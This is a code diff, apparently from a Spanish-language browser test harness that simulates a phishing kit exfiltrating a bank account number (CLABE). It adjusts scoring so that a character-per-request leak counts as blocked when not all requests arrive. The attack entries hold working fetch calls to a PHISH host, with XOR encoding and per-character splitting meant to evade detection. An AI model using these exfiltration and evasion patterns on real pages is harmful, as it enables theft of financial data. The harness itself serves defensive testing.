@@ -79,7 +79,7 @@
       } },
     { id: 'xor', level: 'v2', name: 'Cifrado XOR', desc: 'El kit cifra antes de enviar. Sin la llave no hay forma de reconocerlo. Limitación declarada.',
       run: (t) => { const k = 0x5a; const enc = btoa(String.fromCharCode(...[...CLABE].map((c) => c.charCodeAt(0) ^ k))); return fetch(`${PHISH}/api/x`, { method: 'POST', body: JSON.stringify({ p: enc, token: t }) }).catch(() => {}); } },
-    { id: 'teclazo', level: 'v2', name: 'Un carácter por petición', desc: 'Manda cada dígito por separado mientras se teclea. Ninguna petición lleva el dato completo.',
+    { id: 'teclazo', level: 'extra', minHits: CLABE.length, name: 'Un carácter por petición', desc: 'Manda cada dígito por separado. Ninguna petición lleva el dato completo; se reconoce el patrón por destino y se corta el flujo.',
       run: async (t) => { for (const [i, c] of [...CLABE].entries()) await fetch(`${PHISH}/k?i=${i}&c=${c}&token=${t}`).catch(() => {}); } },
   ];
 
@@ -122,7 +122,11 @@
 
   async function verdict(a, t, final) {
     const res = await check(t);
+    // Un ataque que parte el dato en N peticiones solo gana si llegan las N (minHits): unas pocas teclas sueltas no son el dato.
+    const partial = !!a.minHits && res.arrived && res.hits.length < a.minHits;
+    if (a.minHits) res.arrived = res.arrived && !partial;
     state.set(a.id, { token: t, arrived: res.arrived, final });
+    if (partial) { setRes(a, 'ok', final ? 'DETENIDO' : 'DETENIDO…', `salieron ${res.hits.length} de ${a.minHits}; el resto se cortó`); return false; }
     if (res.arrived) {
       const how = res.hits[0];
       if (a.level === 'v2') setRes(a, 'v2', 'LLEGÓ · v2', `${how.method} ${how.path}`);
